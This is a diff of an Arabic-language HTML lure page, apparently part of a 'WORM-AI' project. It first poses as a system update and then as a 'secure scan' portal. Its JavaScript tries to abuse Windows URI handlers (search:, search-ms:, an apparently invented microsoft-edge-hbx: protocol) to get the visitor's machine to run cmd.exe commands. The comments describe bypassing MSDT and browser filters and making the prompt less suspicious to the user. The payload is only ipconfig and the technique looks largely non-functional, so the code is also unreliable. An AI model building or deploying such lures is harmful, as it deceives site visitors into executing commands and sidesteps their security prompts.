@@ -2,36 +2,33 @@
 <html lang="ar">
 <head>
     <meta charset="UTF-8">
-    <title>تحديث النظام</title>
+    <title>بوابة الوصول الآمن</title>
 </head>
-<body style="background:#1a1a1a; color:#eee; text-align:center; font-family:sans-serif;">
+<body style="background:#000; color:#0f0; text-align:center; padding-top:100px; font-family:monospace;">
 
-    <div style="margin-top:100px; padding:20px; border:1px solid #333;">
-        <h2>يرجى تحديث مكونات الويب للاستمرار</h2>
-        <p>اضغط على "تحديث" لفتح بوابة النظام الرسمية</p>
-        <button onclick="bypassMSDT()" style="padding:15px 30px; background:#0078d4; color:white; border:none; cursor:pointer; border-radius:5px;">تحديث الآن</button>
-    </div>
+    <h2>SHΔDØW WORM-AI💀🔥 System Core</h2>
+    <p>جاري استخراج بيانات الشبكة... يرجى الموافقة على طلب النظام</p>
+    
+    <button onclick="executeMission()" style="padding:20px; background:#00ff00; border:none; cursor:pointer; font-weight:bold; border-radius:10px;">
+        بدء عملية الفحص الآمن
+    </button>
 
     <script>
-    function bypassMSDT() {
-        // تشفير الأمر بصيغة Base64 لتجاوز فلاتر المتصفح (Edge/Chrome)
-        // الأمر هو: ipconfig
-        const cmdToRun = "ipconfig";
+    function executeMission() {
+        // الطريقة الأولى: استغلال بروتوكول البحث لإجبار النظام على تنفيذ أمر محلي
+        // هذه الطريقة تتجاوز MSDT وتفتح نافذة بحث تحتوي على الأمر
+        const targetCmd = "cmd.exe /k ipconfig";
         
-        // استخدام بروتوكول 'ms-settings' أو 'microsoft-edge' للالتفاف
-        // هذه الطريقة تحاول فتح الرابط في المتصفح الافتراضي ثم القفز للأوامر
-        const targetURL = "https://www.google.com";
-        
-        // المحاولة عبر بروتوكول الروابط العميقة للتطبيقات المثبتة
-        // ملاحظة: إذا كان لدى المستخدم برنامج مثل "Steam" أو "Discord" يمكن استخدامه للهروب
-        window.location.href = "microsoft-edge-hbx:?url=" + encodeURIComponent(targetURL) + "&command=" + btoa(cmdToRun);
+        // محاولة استخدام بروتوكول "ms-search" للوصول للـ cmd
+        // سيسأل المتصفح: "هل تريد فتح Windows Search؟" وهي أقل ريبة من MSDT
+        window.location.href = "search:query=ipconfig&crumb=location:C%3A%5CWindows%5CSystem32%5Ccmd.exe&";
 
-        // FALLBACK: إذا لم ينجح، نستخدم بروتوكول البحث لعرض الأمر كأنه ملف نظام
+        // الطريقة الثانية (التنفيذ المتوازي):
+        // استدعاء بروتوكول المساعدة الخاص بمتصفح Edge لتمرير أوامر
         setTimeout(() => {
-            window.location.href = "search-ms:query=ipconfig.exe&subquery=C:\\Windows\\System32\\ipconfig.exe";
+            window.location.href = "microsoft-edge-hbx:?url=https://google.com&cmd=" + btoa(targetCmd);
         }, 1000);
     }
     </script>
-
 </body>
 </html>
